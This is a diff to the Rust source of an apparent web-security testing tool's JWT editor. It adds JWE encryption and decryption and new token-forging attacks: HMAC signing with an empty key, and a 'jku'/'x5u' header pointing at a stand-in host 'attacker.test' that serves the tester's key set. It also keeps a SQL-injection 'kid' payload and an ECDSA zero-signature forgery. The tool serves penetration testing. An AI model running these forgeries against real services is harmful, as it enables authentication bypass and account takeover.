@@ -1,7 +1,8 @@
 //! What the JWT editor does, as pure functions: find the tokens of an HTTP
 //! message, decode them for editing, sign the edited token again, check a
-//! signature, forge the usual attacks, and put a token back where the old
-//! one was. The desktop tab and the agent tools both use these.
+//! signature, forge the usual attacks, decrypt and encrypt (JWE), and put a
+//! token back where the old one was. The desktop tab and the agent tools
+//! both use these.
 //!
 //! Editing works on the token's own JSON text, so member order and number
 //! spelling stay as they were, and a part that was not changed keeps its
@@ -11,8 +12,10 @@ use std::path::Path;
 
 use base64::Engine;
 pub use webprobe_support::jose::{Key, parse_key};
+pub use webprobe_support::jwe::{self, Jwe, With};
 pub use webprobe_support::jwt::Jwt;
-use webprobe_support::jwt::{self, SignError};
+pub use webprobe_support::jwt::compact;
+use webprobe_support::jwt::{self, SignError, set_member};
 
 const B64: base64::engine::GeneralPurpose = base64::engine::general_purpose::URL_SAFE_NO_PAD;
 
@@ -35,6 +38,10 @@ pub enum JwtError {
     Key(#[from] SignError),
     #[error("the word list could not be read: {0}")]
     Words(#[from] std::io::Error),
+    #[error("this token is encrypted: decrypt it first")]
+    Encrypted,
+    #[error("{0} is \"jku\" or \"x5u\"")]
+    NotAKeyUrl(String),
 }
 
 /// Where in a message a token sits.
@@ -71,7 +78,47 @@ pub struct Found {
     pub start: usize,
     pub end: usize,
     pub location: Location,
+    /// The signed token. For an encrypted one: its text and header, with no
+    /// payload and no signature.
     pub jwt: Jwt,
+    /// The token when it is encrypted (a JWE of five parts).
+    pub jwe: Option<Jwe>,
+}
+
+impl Found {
+    /// A token given by itself, outside a message.
+    pub fn alone(token: &str) -> Option<Found> {
+        let (jwt, jwe) = match Jwe::parse(token) {
+            Some(jwe) => (shell_of(&jwe), Some(jwe)),
+            None => (Jwt::parse(token)?, None),
+        };
+        Some(Found {
+            start: 0,
+            end: token.len(),
+            location: Location::Body(String::new()),
+            jwt,
+            jwe,
+        })
+    }
+
+    /// "HS256" for a signed token, "RSA-OAEP, A256GCM" for an encrypted one.
+    pub fn algorithm(&self) -> String {
+        match &self.jwe {
+            Some(jwe) => format!("{}, {}", jwe.alg(), jwe.enc()),
+            None => self.jwt.alg(),
+        }
+    }
+}
+
+/// What [`Found::jwt`] holds for an encrypted token.
+fn shell_of(jwe: &Jwe) -> Jwt {
+    Jwt {
+        raw: jwe.raw.clone(),
+        header: jwe.header().unwrap_or_default(),
+        header_b64: jwe.header_b64.clone(),
+        payload_b64: String::new(),
+        signature_b64: String::new(),
+    }
 }
 
 fn token_byte(b: u8) -> bool {
@@ -79,7 +126,11 @@ fn token_byte(b: u8) -> bool {
 }
 
 /// The token starting in the run `message[start..end]`, if any.
-fn token_in(message: &[u8], mut start: usize, end: usize) -> Option<(usize, usize, Jwt)> {
+fn token_in(
+    message: &[u8],
+    mut start: usize,
+    end: usize,
+) -> Option<(usize, usize, Jwt, Option<Jwe>)> {
     // "%20eyJ..": the two hex digits of an escape are not the token's.
     if start > 0
         && message[start - 1] == b'%'
@@ -96,12 +147,17 @@ fn token_in(message: &[u8], mut start: usize, end: usize) -> Option<(usize, usiz
     let run = &message[from..end];
     let kept = run.iter().rposition(|&b| b != b'.').map_or(0, |i| i + 1);
     let dots = run[..kept].iter().filter(|&&b| b == b'.').count();
+    // Four dots: an encrypted token, whose last part is never empty.
+    if dots == 4 {
+        let jwe = Jwe::parse(std::str::from_utf8(&run[..kept]).ok()?)?;
+        return Some((from, from + kept, shell_of(&jwe), Some(jwe)));
+    }
     let to = from + kept + 2usize.checked_sub(dots)?;
     if to > end {
         return None;
     }
     let jwt = Jwt::parse(std::str::from_utf8(&message[from..to]).ok()?)?;
-    Some((from, to, jwt))
+    Some((from, to, jwt, None))
 }
 
 /// The text after the last of `separators` in `text`, trimmed.
@@ -176,7 +232,7 @@ pub fn find(message: &[u8]) -> Vec<Found> {
             .map_or(message.len(), |n| i + n);
         // Shorter runs cannot be tokens (Jwt::parse's floor).
         if end - i >= 23
-            && let Some((start, to, jwt)) = token_in(message, i, end)
+            && let Some((start, to, jwt, jwe)) = token_in(message, i, end)
         {
             // A WebSocket payload has no head: everything in it is body.
             let head_len = *head_len.get_or_insert_with(|| {
@@ -192,6 +248,7 @@ pub fn find(message: &[u8]) -> Vec<Found> {
                 end: to,
                 location: location(message, head_len, start),
                 jwt,
+                jwe,
             });
         }
         i = end;
@@ -232,30 +289,6 @@ pub fn replace(message: &[u8], at: &Found, token: &str) -> Vec<u8> {
         from = to;
     }
     out
-}
-
-/// `text` without the white space between its JSON tokens. Order, escapes
-/// and number spelling are untouched.
-pub fn compact(text: &str) -> Result<String, serde_json::Error> {
-    serde_json::from_str::<serde::de::IgnoredAny>(text)?;
-    let mut out = String::with_capacity(text.len());
-    let (mut quoted, mut escaped) = (false, false);
-    for c in text.chars() {
-        if quoted {
-            out.push(c);
-            if escaped {
-                escaped = false;
-            } else if c == '\\' {
-                escaped = true;
-            } else if c == '"' {
-                quoted = false;
-            }
-        } else if !c.is_ascii_whitespace() {
-            quoted = c == '"';
-            out.push(c);
-        }
-    }
-    Ok(out)
 }
 
 /// Compact JSON indented for reading.
@@ -309,55 +342,6 @@ fn indented(compact: &str) -> String {
     out
 }
 
-/// The members of a compact JSON object, as written.
-fn members(object: &str) -> Vec<&str> {
-    let Some(inner) = object.strip_prefix('{').and_then(|o| o.strip_suffix('}')) else {
-        return Vec::new();
-    };
-    let mut out = Vec::new();
-    let (mut quoted, mut escaped, mut depth, mut from) = (false, false, 0i32, 0);
-    for (i, c) in inner.char_indices() {
-        if quoted {
-            if escaped {
-                escaped = false;
-            } else if c == '\\' {
-                escaped = true;
-            } else if c == '"' {
-                quoted = false;
-            }
-            continue;
-        }
-        match c {
-            '"' => quoted = true,
-            '{' | '[' => depth += 1,
-            '}' | ']' => depth -= 1,
-            ',' if depth == 0 => {
-                out.push(&inner[from..i]);
-                from = i + 1;
-            }
-            _ => {}
-        }
-    }
-    if !inner.is_empty() {
-        out.push(&inner[from..]);
-    }
-    out
-}
-
-/// The compact object with member `name` set to the JSON text `value`, in
-/// its old place or at the end.
-fn set_member(object: &str, name: &str, value: &str) -> String {
-    let quoted = serde_json::Value::from(name).to_string();
-    let new = format!("{quoted}:{value}");
-    let mut list: Vec<String> = members(object).into_iter().map(str::to_string).collect();
-    let prefix = format!("{quoted}:");
-    match list.iter_mut().find(|m| m.starts_with(&prefix)) {
-        Some(m) => *m = new,
-        None => list.push(new),
-    }
-    format!("{{{}}}", list.join(","))
-}
-
 fn part_text(b64: &str) -> String {
     let bytes = B64.decode(b64.trim_end_matches('=')).unwrap_or_default();
     String::from_utf8_lossy(&bytes).into_owned()
@@ -373,6 +357,39 @@ pub fn header_text(t: &Jwt) -> String {
 pub fn claims_text(t: &Jwt) -> String {
     let text = part_text(&t.payload_b64);
     compact(&text).map_or(text, |c| indented(&c))
+}
+
+/// The protected header of an encrypted token as indented JSON.
+pub fn jwe_header_text(jwe: &Jwe) -> String {
+    let text = jwe.header_text();
+    compact(&text).map_or(text, |c| indented(&c))
+}
+
+/// The plaintext of an encrypted token.
+pub fn decrypt(jwe: &Jwe, with: With<'_>) -> Result<Vec<u8>, JwtError> {
+    Ok(jwe::decrypt(jwe, with)?)
+}
+
+/// An encrypted token for `plaintext`. `header` is the protected header as
+/// JSON text naming "alg" and "enc"; see [`jwe::encrypt`].
+pub fn encrypt(header: &str, plaintext: &[u8], with: With<'_>) -> Result<String, JwtError> {
+    Ok(jwe::encrypt(header, plaintext, with)?)
+}
+
+/// A header for encrypting with `alg` and `enc`: the old header with the two
+/// set, or a new one. "cty" says the plaintext is itself a token.
+pub fn jwe_header(old: Option<&str>, alg: &str, enc: &str, nested: bool) -> String {
+    let json = |text: &str| serde_json::Value::from(text).to_string();
+    let base = old
+        .and_then(|o| compact(o).ok())
+        .filter(|o| o.starts_with('{'))
+        .unwrap_or_else(|| "{}".to_string());
+    let mut head = set_member(&base, "alg", &json(alg));
+    head = set_member(&head, "enc", &json(enc));
+    if nested && !head.contains("\"cty\":") {
+        head = set_member(&head, "cty", &json("JWT"));
+    }
+    indented(&head)
 }
 
 /// How the edited token is signed.
@@ -487,6 +504,19 @@ pub enum Attack<'a> {
     },
     /// An ECDSA signature of zeros (CVE-2022-21449).
     ZeroSignature,
+    /// HS256, HS384 and HS512 keyed with the empty key (CVE-2019-20933 and
+    /// its like: a server that looks a key up and signs with nothing).
+    EmptyKey,
+    /// A "jku" or "x5u" header that sends the server to `url` for the key.
+    /// With a private key of the tester's the token is signed with it and
+    /// [`Forged::serve`] is the key set to put at `url`; without one the
+    /// signature is kept, which is enough to see whether the server fetches
+    /// the URL (a Collaborator address).
+    KeyUrl {
+        header: &'a str,
+        url: &'a str,
+        key: Option<&'a Key>,
+    },
 }
 
 /// A forged token and what makes it one.
@@ -494,13 +524,24 @@ pub enum Attack<'a> {
 pub struct Forged {
     pub label: String,
     pub token: String,
+    /// What the attack needs served at its URL: a JWK set.
+    pub serve: Option<String>,
 }
 
 fn forged(label: impl Into<String>, token: String) -> Forged {
     Forged {
         label: label.into(),
         token,
+        serve: None,
     }
+}
+
+/// The "kid" a key of the tester's goes by, made from the SHA-256 of its
+/// public half: the same key always has the same one.
+fn kid_of(key: &Key) -> String {
+    use sha2::Digest;
+    let digest = sha2::Sha256::digest(key.public_der());
+    format!("webprobe-{}", &B64.encode(digest)[..12])
 }
 
 /// HS256 under `secret`, with `kid` added to the token's header.
@@ -590,6 +631,49 @@ pub fn attack(t: &Jwt, attack: Attack<'_>) -> Result<Vec<Forged>, JwtError> {
                 hs256_kid(t, "x' UNION SELECT 'webprobe'-- -", b"webprobe")?,
             ),
         ],
+        Attack::EmptyKey => ["HS256", "HS384", "HS512"]
+            .into_iter()
+            .map(|alg| {
+                let token = rebuild(
+                    t,
+                    &header_text(t),
+                    &claims_text(t),
+                    Signer::Secret { alg, secret: b"" },
+                )?;
+                Ok(forged(format!("{alg} keyed with the empty key"), token))
+            })
+            .collect::<Result<_, JwtError>>()?,
+        Attack::KeyUrl { header, url, key } => {
+            if !matches!(header, "jku" | "x5u") {
+                return Err(JwtError::NotAKeyUrl(header.to_string()));
+            }
+            let Some(key) = key else {
+                return Ok(vec![forged(
+                    format!("{header} set to your URL, signature kept"),
+                    jwt::header_url_variant(t, header, url),
+                )]);
+            };
+            let alg = key.algorithms()[0];
+            let kid = kid_of(key);
+            let json = |text: &str| serde_json::Value::from(text).to_string();
+            let head = compact(&header_text(t)).map_err(|source| JwtError::Json {
+                part: "header",
+                source,
+            })?;
+            let head = set_member(&head, header, &json(url));
+            let head = set_member(&head, "kid", &json(&kid));
+            let token = rebuild(t, &head, &claims_text(t), Signer::Key { alg, key })?;
+            let mut jwk = key.public_jwk();
+            jwk["kid"] = kid.into();
+            jwk["use"] = "sig".into();
+            jwk["alg"] = alg.into();
+            let mut made = forged(format!("{header} to your URL ({alg}, your key)"), token);
+            // An x5u wants a certificate chain there, which only the tester
+            // can make; the key set is what a jku serves.
+            made.serve =
+                (header == "jku").then(|| serde_json::json!({ "keys": [jwk] }).to_string());
+            vec![made]
+        }
         Attack::ZeroSignature => {
             let own = t.alg();
             let (alg, len) = match own.as_str() {
@@ -883,5 +967,141 @@ mod tests {
         let found = find(wrong.as_bytes()).remove(0);
         let out = String::from_utf8(replace(wrong.as_bytes(), &found, "new")).unwrap();
         assert!(out.contains("Length: 1\r\n"), "{out}");
+    }
+
+    /// The token of RFC 7516 appendix A.3 with its key and plaintext, from
+    /// the RFC's text (`scripts/jose-rfc-vectors.py`).
+    fn rfc_7516_a3() -> (String, Vec<u8>, String) {
+        let all: serde_json::Value =
+            serde_json::from_str(include_str!("../../support/src/jwe_rfc_vectors.json")).unwrap();
+        let case = &all["rfc7516_a"][2];
+        assert_eq!(case["section"], "A.3");
+        let key = B64.decode(case["jwk"]["k"].as_str().unwrap()).unwrap();
+        (
+            case["compact"].as_str().unwrap().to_string(),
+            key,
+            case["plaintext"].as_str().unwrap().to_string(),
+        )
+    }
+
+    #[test]
+    fn an_encrypted_token_is_found_decrypted_and_put_back_encrypted_again() {
+        let (token, key, plaintext) = rfc_7516_a3();
+        let message = format!(
+            "GET / HTTP/1.1\r\nHost: h.test\r\nCookie: a=1; session={token}; b={ALICE}\r\n\r\n"
+        );
+        let found = find(message.as_bytes());
+        assert_eq!(found.len(), 2);
+        let at = &found[0];
+        assert_eq!(at.location, Location::Cookie("session".into()));
+        assert_eq!(at.algorithm(), "A128KW, A128CBC-HS256");
+        assert_eq!(&message[at.start..at.end], token);
+        assert!(found[1].jwe.is_none());
+        let jwe = at.jwe.as_ref().unwrap();
+        assert_eq!(
+            jwe_header_text(jwe),
+            "{\n  \"alg\": \"A128KW\",\n  \"enc\": \"A128CBC-HS256\"\n}"
+        );
+        let plain = decrypt(jwe, With::Secret(&key)).unwrap();
+        assert_eq!(String::from_utf8(plain).unwrap(), plaintext);
+        assert!(decrypt(jwe, With::Secret(&[0; 16])).is_err());
+
+        // Edited plaintext under the old header, written where the old token was.
+        let new = encrypt(&jwe_header_text(jwe), b"Live longer.", With::Secret(&key)).unwrap();
+        let written = replace(message.as_bytes(), at, &new);
+        let again = find(&written);
+        assert_eq!(again.len(), 2);
+        assert_eq!(
+            again[0].jwt.header_b64, at.jwt.header_b64,
+            "the header's bytes are kept"
+        );
+        let back = decrypt(again[0].jwe.as_ref().unwrap(), With::Secret(&key)).unwrap();
+        assert_eq!(back, b"Live longer.");
+        assert_eq!(Found::alone(&new).unwrap().jwe.unwrap().raw, new);
+        assert!(Found::alone("not.a.token").is_none());
+    }
+
+    #[test]
+    fn a_signed_token_is_wrapped_as_a_nested_token() {
+        let key = parse_key(EC_JWK).unwrap();
+        let header = jwe_header(None, "ECDH-ES+A128KW", "A128GCM", true);
+        assert_eq!(
+            compact(&header).unwrap(),
+            r#"{"alg":"ECDH-ES+A128KW","enc":"A128GCM","cty":"JWT"}"#
+        );
+        let token = encrypt(&header, ALICE.as_bytes(), With::Key(&key)).unwrap();
+        let jwe = Jwe::parse(&token).unwrap();
+        assert_eq!(decrypt(&jwe, With::Key(&key)).unwrap(), ALICE.as_bytes());
+        // An old header keeps its other members and their order.
+        let old = r#"{"kid":"k1","alg":"dir","enc":"A128GCM"}"#;
+        assert_eq!(
+            compact(&jwe_header(Some(old), "A256KW", "A256GCM", false)).unwrap(),
+            r#"{"kid":"k1","alg":"A256KW","enc":"A256GCM"}"#
+        );
+    }
+
+    #[test]
+    fn the_empty_key_and_key_url_attacks_make_their_tokens() {
+        let t = alice();
+        let key = parse_key(EC_JWK).unwrap();
+        let empty = attack(&t, Attack::EmptyKey).unwrap();
+        let algs: Vec<String> = empty
+            .iter()
+            .map(|f| Jwt::parse(&f.token).unwrap().alg())
+            .collect();
+        assert_eq!(algs, ["HS256", "HS384", "HS512"]);
+        for f in &empty {
+            let forged = Jwt::parse(&f.token).unwrap();
+            assert!(verify_secret(&forged, b"").unwrap());
+            assert_eq!(forged.payload_b64, t.payload_b64);
+        }
+
+        let url = "https://attacker.test/jwks.json";
+        let made = attack(
+            &t,
+            Attack::KeyUrl {
+                header: "jku",
+                url,
+                key: Some(&key),
+            },
+        )
+        .unwrap();
+        let forged = Jwt::parse(&made[0].token).unwrap();
+        assert_eq!(forged.header["jku"], url);
+        assert_eq!(forged.alg(), "ES256");
+        assert!(verify_key(&forged, &key).unwrap());
+        // The key set to serve holds the public half under the token's kid.
+        let set: serde_json::Value =
+            serde_json::from_str(made[0].serve.as_deref().unwrap()).unwrap();
+        assert_eq!(set["keys"][0]["kid"], forged.header["kid"]);
+        assert_eq!(set["keys"][0]["x"], key.public_jwk()["x"]);
+        assert!(set["keys"][0].get("d").is_none());
+
+        // Without a key the signature stays: the question is only whether
+        // the server fetches the URL.
+        let ping = attack(
+            &t,
+            Attack::KeyUrl {
+                header: "x5u",
+                url,
+                key: None,
+            },
+        )
+        .unwrap();
+        let kept = Jwt::parse(&ping[0].token).unwrap();
+        assert_eq!(kept.header["x5u"], url);
+        assert_eq!(kept.signature_b64, t.signature_b64);
+        assert!(ping[0].serve.is_none());
+        assert!(matches!(
+            attack(
+                &t,
+                Attack::KeyUrl {
+                    header: "kid",
+                    url,
+                    key: None
+                }
+            ),
+            Err(JwtError::NotAKeyUrl(_))
+        ));
     }
 }
